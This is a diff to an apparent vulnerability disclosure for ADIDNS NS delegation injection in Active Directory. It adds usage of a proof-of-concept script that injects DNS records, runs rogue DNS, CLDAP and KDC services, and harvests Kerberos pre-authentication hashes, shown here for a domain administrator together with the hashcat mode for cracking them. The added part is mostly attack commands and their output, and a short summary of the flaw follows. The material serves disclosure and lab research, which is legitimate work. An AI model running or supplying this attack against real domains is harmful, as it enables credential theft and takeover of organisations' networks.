@@ -3,6 +3,75 @@ ADIDNS NS Delegation Injection Enables DC Locator Hijack and Kerberos Credential
 
 # ADIDNS NS Delegation Injection Enables DC Locator Hijack and Kerberos Credential Theft
 
+## Using msdcs_hijack_poc.py
+
+```
+sudo python3 msdcs_hijack_poc.py \
+      --domain cve.local --attacker-ip 192.168.15.238 \
+      --real-dc 192.168.15.252 --member-ip 192.168.15.253 \
+      --user 'cve.local/bob.marley:P@ssw0rd!' \
+      --inject --iptables --proxy --out loot.krb5pa
+```
+
+### Expected Output
+
+```
+23:46:18.668  ================================================================
+23:46:18.669  ADIDNS NS Delegation — DC Locator Hijack PoC
+23:46:18.669  ================================================================
+23:46:18.669    domain:      cve.local (CVE)
+23:46:18.669    forest:      cve.local
+23:46:18.669    dc-name:     rogue.cve.local (ROGUE)
+23:46:18.669    attacker:    192.168.15.238
+23:46:18.669    real DC:     192.168.15.252
+23:46:18.669    site:        Default-First-Site-Name
+23:46:18.669    KDC mode:    PROXY -> 192.168.15.252
+23:46:18.669    output:      loot.krb5pa
+23:46:18.669    inject:      True
+23:46:18.669    iptables:    True (192.168.15.253)
+23:46:18.669  
+23:46:18.669    Chain: rogue NS (:53) -> rogue CLDAP (:389) -> rogue KDC (:88)
+23:46:18.669  ================================================================
+23:46:18.669  
+23:46:18.669  [*] Step 1: Injecting ADIDNS records...
+23:46:18.944  [+] LDAP bound as cve.local\bob.marley
+23:46:18.958  [+] A ns1._msdcs.cve.local -> 192.168.15.238 (appended)
+23:46:18.960  [+] NS dc._msdcs.cve.local -> ns1._msdcs.cve.local (appended)
+23:46:18.962  [+] A rogue.cve.local -> 192.168.15.238 (appended)
+23:46:18.962  
+23:46:18.963  [*] Step 2: Setting up iptables forwarding...
+23:46:18.968  [+] iptables: forwarding 192.168.15.253 -> 192.168.15.252 (except KDC/CLDAP)
+23:46:18.968  
+23:46:18.968  [*] Fetching domain GUID from real DC...
+23:46:18.990  [+] Domain GUID: {4675c50b-0299-41c9-a117-40d5f3156af2}
+23:46:18.991  [NS]  listening on 0.0.0.0:53/udp
+23:46:18.991  [CLDAP] listening on 0.0.0.0:389/udp  dc=rogue.cve.local  flags=0x0003F3FD
+23:46:18.991  
+23:46:18.991  [*] All services running. Waiting for targets...
+23:46:18.991      Trigger: reboot member, or run on member:
+23:46:18.991  [KDC]  listening on 0.0.0.0:88 (udp+tcp), mode PROXY -> 192.168.15.252
+23:46:18.991        ipconfig /flushdns && nltest /dsgetdc:cve.local /force
+23:46:18.992      Press Ctrl+C to stop.
+23:46:18.992  
+```
+
+## Windows Login
+
+When a user logs in, or if you want to test then do a runas for another user from a client joined machine, we will retrieve the hash.
+
+With the iptables and proxy, the user will still be able to login normally also.
+
+### Expected Results
+
+```
+23:47:36.444  [CLDAP] 192.168.15.253   ping: DnsDomain=cve.local Host=WIN-EATQUVJV5HU NtVer=0x20000016
+23:47:36.551  [KDC]  192.168.15.253  proxying no-preauth AS-REQ administrator@cve.local
+23:47:36.557  [KDC]  192.168.15.253  *** HARVESTED administrator@cve.local (etype 18, hashcat -m 19900) ***
+23:47:36.557         $krb5pa$18$administrator$cve.local$2ac461b2ac5c713cdce218d8fa4a5982887d13ad57b953e8acd4c89033bb04bc9bf0f15f8fe83b30644d063c32d68cfe2d644a16e2608481
+23:47:36.557  [KDC]  192.168.15.253  proxying preauth'd AS-REQ administrator@cve.local
+23:47:36.569  [CLDAP] 192.168.15.253   ping: DnsDomain=cve.local. Host=WIN-EATQUVJV5HU NtVer=0x20000016
+```
+
 ## Summary
 
 A vulnerability in default Active Directory-Integrated DNS (ADIDNS) zone permissions allows any authenticated domain user to inject NS delegation records into the `_msdcs.<forest>` forest DNS zone. This creates a zone cut that causes Domain Controller DNS servers to delegate DC locator SRV queries to an attacker-controlled nameserver, enabling transparent interception and harvesting of Kerberos AS-REQ pre-authentication credentials from domain members.
